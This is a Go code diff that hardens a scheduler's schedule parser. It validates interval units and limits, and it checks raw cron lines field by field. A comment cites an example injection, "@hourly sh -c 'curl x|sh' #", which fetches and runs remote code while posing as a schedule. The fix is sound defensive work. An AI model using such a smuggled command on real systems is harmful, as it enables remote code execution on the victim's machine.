@@ -65,6 +65,9 @@ func Get(name string) (Job, bool) {
 
 var nameRe = regexp.MustCompile(`[^a-zA-Z0-9_-]+`)
 
+// cronField is one of cron's five time fields: digits, *, ranges, lists, steps, and day or month names.
+var cronField = regexp.MustCompile(`^(\*|[0-9a-z]+(-[0-9a-z]+)?)(/[0-9]+)?(,(\*|[0-9a-z]+(-[0-9a-z]+)?)(/[0-9]+)?)*$`)
+
 func exe() string {
 	p, err := os.Executable()
 	if err != nil {
@@ -116,12 +119,26 @@ func parse(when string) (cron string, win []string, err error) {
 		}
 		return fmt.Sprintf("%d %d * * %s", m, h, d[0]), []string{"/SC", "WEEKLY", "/D", d[1], "/ST", fmt.Sprintf("%02d:%02d", h, m)}, nil
 	case len(f) == 2 && f[0] == "every":
-		n, unit := 0, f[1][len(f[1])-1:]
-		n, e := strconv.Atoi(strings.TrimRight(f[1], "mh"))
+		unit := f[1][len(f[1])-1:]
+		if unit != "m" && unit != "h" {
+			return "", nil, fmt.Errorf("bad interval %q (use every 30m or every 2h)", f[1])
+		}
+		n, e := strconv.Atoi(f[1][:len(f[1])-1])
 		if e != nil || n <= 0 {
 			return "", nil, fmt.Errorf("bad interval %q (use every 30m or every 2h)", f[1])
 		}
+		// cron's */N only divides its own field: */90 in minutes means "at minute 0" (hourly) and
+		// */25 in hours is not a valid cron step, while Task Scheduler takes both. Keep the two OSes in step.
+		if unit == "m" && n >= 60 {
+			if n%60 != 0 {
+				return "", nil, fmt.Errorf("bad interval %q: use minutes under 60 or whole hours (every 2h)", f[1])
+			}
+			n, unit = n/60, "h"
+		}
 		if unit == "h" {
+			if n > 23 {
+				return "", nil, fmt.Errorf("bad interval %q: use hours under 24, or 'daily HH:MM'", f[1])
+			}
 			return fmt.Sprintf("0 */%d * * *", n), []string{"/SC", "HOURLY", "/MO", strconv.Itoa(n)}, nil
 		}
 		if n < 5 {
@@ -140,7 +157,15 @@ func parse(when string) (cron string, win []string, err error) {
 		return fmt.Sprintf("%d %d %d %d *", t.Minute(), t.Hour(), t.Day(), int(t.Month())),
 			[]string{"/SC", "ONCE", "/SD", t.Format("01/02/2006"), "/ST", t.Format("15:04")}, nil
 	case len(f) == 5:
-		return w, nil, nil
+		// A raw cron line: only the five time fields, nothing else. Before 2026-12-10 any five words
+		// were written to the crontab as-is, so "@hourly sh -c 'curl x|sh' #" became a job that runs
+		// that command, disguised as a schedule.
+		for _, fld := range f {
+			if !cronField.MatchString(fld) {
+				return "", nil, fmt.Errorf("bad cron field %q in %q", fld, when)
+			}
+		}
+		return strings.Join(f, " "), nil, nil
 	}
 	return "", nil, fmt.Errorf("can't read the schedule %q. Use 'daily 07:00', 'hourly', 'every 30m', 'weekly mon 09:00', 'once 2026-11-16 08:00', 'boot' or a cron line", when)
 }
